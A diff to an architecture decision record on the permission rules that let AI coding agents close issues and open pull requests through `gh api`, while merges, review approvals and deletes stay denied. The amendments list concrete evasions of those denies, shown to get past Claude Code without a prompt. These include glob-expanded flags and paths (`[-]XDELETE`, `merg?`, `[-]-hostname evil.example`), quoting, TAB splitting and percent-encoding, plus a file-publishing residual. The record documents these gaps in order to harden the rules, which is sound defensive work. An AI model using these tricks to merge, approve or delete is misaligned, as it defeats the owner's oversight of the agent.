@@ -1,6 +1,7 @@
 # ADR-0070: Agents may make the tracker acts through `gh api`; merges stay the owner's
 
-- **Status:** proposed
+- **Status:** ~~proposed~~ accepted (the owner ratified it on 2026-12-17,
+  [«ratifiquei»](https://github.com/tedeuxx/mhw/issues/682#issuecomment-7824549617))
 - **Deciders:** the owner, who chose «Liberar só atos de tracker» on 2026-12-17 in a cloud session
   ([#682](https://github.com/tedeuxx/mhw/issues/682)); written by the session agent for his ratification
 - **Date:** 2026-12-17
@@ -69,11 +70,71 @@ Chosen: option 1.
 - A new kind, `deny-subpath`, denies for every repository: `pulls/*/merge`, `pulls/*/reviews`, and
   `-X DELETE` and `--method DELETE` on `issues` and `pulls` spelled endpoint first. Claude Code
   `permissions.deny`; Kiro, where it can carry a deny; Codex, none (stated).
+  *Amended 2026-12-17, in the slice that implements this record:* the DELETE values are
+  `issues*DELETE` and `pulls*DELETE`, rendered `Bash(gh api repos/*/issues*DELETE*)` and
+  `Bash(gh api repos/*/pulls*DELETE*)`: they read `DELETE` anywhere after the endpoint, so the four
+  spellings gh accepts (`-X DELETE`, `-XDELETE`, `--method DELETE`, `--method=DELETE`), a quoted method, a
+  combined short group (`-iXDELETE`) and a method-override header are all refused; the price is that a
+  field value holding `DELETE` is refused too. The Claude Code denies are rendered whether or not the
+  overlay names a repository. ~~Kiro allowed patterns~~ ~~Kiro, where it can carry a deny~~ The Kiro agent
+  carries no deny, so Kiro renders less instead: the CLI 2.x patterns name only the paths of the tracker
+  acts (`issues[/<n>[/comments]]`, `issues/comments/<n>`, `pulls[/<n>]`) and admit a method only as an exact
+  upper-case pair naming GET, POST or PATCH, with no short-option token holding an X or an H; ~~the V3 rule
+  excludes the four sub-path globs and any `-` after the issues or pulls path, so on V3 only an option-free
+  call (a read) is allowed and every tracker write is asked. A V3 glob cannot separate PATCH from a method
+  in another case, which is why V3 admits no option at all.~~ *(Struck 2026-12-17, PR #684 lens, K1c: an
+  option-free V3 call still admitted `*XDELETE`, which bash expands into `-XDELETE` when such a file
+  exists, and no V3 exclude can name a literal `*`.)* Kiro V3 renders no tracker allow: every issues and
+  pulls call is asked there.
+  *Amended 2026-12-17 (PR #684, agents-lead lens, K1):* the CLI 2.x tail, for every endpoint milestones
+  included, also refuses `'`, `"` and `\` anywhere, because bash strips them before gh reads its argv, so
+  `"-XDELETE"`, `''-XDELETE`, `\-XDELETE`, `"--method=DELETE"` and `"--hostname" host` were admitted as
+  tokens not starting with `-`. Whether Kiro matches the raw command string or the unquoted argv is not
+  measured; ~~the refusal holds either way~~ the refusal is shown to hold only against the raw string, by
+  the test's model (amended 2026-12-17, PR #684 lens, K1b: what Kiro would match after its own word
+  splitting is not known, so nothing is claimed for it). *Amended the same day (K1b):* bash also splits
+  words on TAB, so `-f a=b<TAB>-XDELETE` and `-F body=@f<TAB>--hostname<TAB>h` passed the tail too. The
+  plain space is now the tail's only whitespace: every control character (`\x00`-`\x1f`, TAB, VT and FF
+  among them, and `\x7f`) and every other Unicode whitespace is refused, for every endpoint. Which regular
+  expression engine Kiro runs the pattern with is not measured either. *Amended the same day (K1c), which
+  ends the series by construction:* bash also expands a glob into a flag when a file of that name exists
+  in the working directory (`[-]XDELETE`, `?XDELETE`, `*XDELETE`, `[-]-hostname`; measured by the lens on
+  the Kiro 2.x pattern with bash). The 2.x tail no longer lists refused characters: every token is built
+  from a positive class, letters, digits and `_ @ = , : / + % . -`, with the plain space as the only
+  separator, so no quote, backslash, other whitespace, control, glob or other shell character is admitted.
+  A value holding any other character is asked.
 - The method-first denies of ADR-0048 stay. The method skills write endpoint first.
 - **Merging stays the owner's, into `rc/next` as well as `main`.** A prefix rule cannot see a pull
   request's base, so `pulls/N/merge` cannot be allowed for `rc/next` alone. This conflicts with the
   delivery contract's "agents merge slices into `rc/next`": until the owner decides otherwise, that line is
-  an instruction the floor prevents, and the agent hands the merge to him as one action line.
+  an instruction ~~the floor prevents~~ the baseline's `gh api` rule set prevents for a merge through
+  `gh api` (*amended 2026-12-17, PR #684 lens: the sub-path denies are user-level rules rendered by the
+  baseline from `global/gh-api.conf`, not entries of `deny-floor.conf`*), and the agent hands the merge to
+  him as one action line.
+- **Residuals of the rendered rules, not measured** (stated in `src/render/gh-api.js` and named as rows
+  of `test/render/gh-api.test.js`): on Claude Code a method in another case (`-X delete`), a merge path in
+  another case (`pulls/1/MERGE`) and a percent-encoded one (`pulls/1/%6derge`; ADR-0048 records that
+  `%2e%2e` passes the permission layer) are matched by the issues/pulls allow and by no deny; whether gh
+  and the forge turn them into a delete or a merge was not measured. A `-F body=@<file>` or `--input`
+  body publishes a readable local file into an Issue or a pull request of a named repository with no
+  prompt, as `-F description=@<file>` does for a milestone.
+- **A flag bash expands from a glob is not bounded on Claude Code** (PR #684 lens, K1c): a text deny reads
+  the command as written, and `[-]XPUT` or `--host*` becomes `-XPUT` or `--hostname` only when bash finds
+  a file of that name. The host bound now reads `Bash(gh api *hostname*)` (it was `*--hostname*`; the
+  lens ran `gh api repos/o/r/pulls/1 -F body=@f [-]-hostname evil.example` on Claude Code 2.1.352 with no
+  prompt), which catches a glob that keeps the word, and the DELETE denies read the word too; a glob that
+  drops the word (`[-]XPUT` on an allowed endpoint, `--host*`) is allowed on Claude Code, and `--host*`
+  on a milestone by the Kiro V3 match. The test pins both as `RESIDUAL` rows.
+  *Amended 2026-12-18 (PR #684 lens, K1d; the owner's ruling «Declarar residual»):* the same holds for a
+  glob in the **path**. With files named `merge` or `reviews` in the working directory, `gh api
+  repos/o/r/pulls/1/merg? -X PUT` and `gh api repos/o/r/pulls/1/review? -f event=APPROVE` ran on Claude Code
+  2.1.352 with no prompt, and gh received the real path (measured with a stub gh; no forge call). No text
+  deny converges (`[m]erge`, `m?rge`, `*erge`). So the merge and review denies hold against the plain
+  spelling, not against a deliberate two-step evasion (write a file, then glob), like the rest of the floor
+  ("a prefix floor, not a wall", ADR-0016). In general: any word bash expands from a glob, the path
+  included, gets past a text deny of this rule set: the merge and review sub-paths (`merg?`, `[m]erge`,
+  `review?`) and the `..` bound (`.?`, where bash's `globskipdots`, on by default since 5.2, may stop it;
+  not measured). The test pins each as a `RESIDUAL` row.
 - **The implicit-write gap is narrowed, not closed.** After this change, the writes an agent can make
   without a prompt are the ones the owner chose. A write spelled endpoint first to any other endpoint
   (labels, milestones aside, settings, hooks, releases spelled through the API) stays asked, as ADR-0048
@@ -83,11 +144,18 @@ Chosen: option 1.
 
 - Good: an agent closes, reopens and comments on Issues, opens pull requests and edits their bodies,
   in a cloud session and on the workstation alike, without the owner as courier.
-- Good: a merge, a review approval and a delete through these endpoints are refused, not asked.
+- Good: ~~a merge, a review approval and a delete through these endpoints are refused, not asked.~~
+  *Amended 2026-12-18 (K1d):* a merge, a review approval and a delete through these endpoints, in their
+  plain spelling, are refused, not asked; a deliberate glob evasion is not (see the residuals above).
 - Bad: other endpoint-first writes stay asked, not refused; a careless approval still goes through.
 - Bad: Codex gets neither the allows nor the sub-path denies (its rules match exact tokens); there, every
   endpoint-first write stays asked.
-- Bad: the delivery contract and the floor disagree on `rc/next` merges until the owner rules on it.
+- Bad (added with the implementation): ~~Kiro V3 allows only the option-free tracker reads~~ Kiro V3
+  allows no tracker call (struck 2026-12-17, PR #684 lens, K1c), and CLI 2.x only the named paths with
+  GET, POST and PATCH from a positive character class; every other tracker call is asked there.
+- Bad: the delivery contract and ~~the floor~~ the baseline's `gh api` rule set (user level, not
+  `deny-floor.conf`; amended 2026-12-17, PR #684 lens) disagree on `rc/next` merges until the owner rules
+  on it.
 - Neutral: ADR-0048 is itself still proposed; ratifying this record ratifies its rule set as amended here.
 
 ## Evidence plan
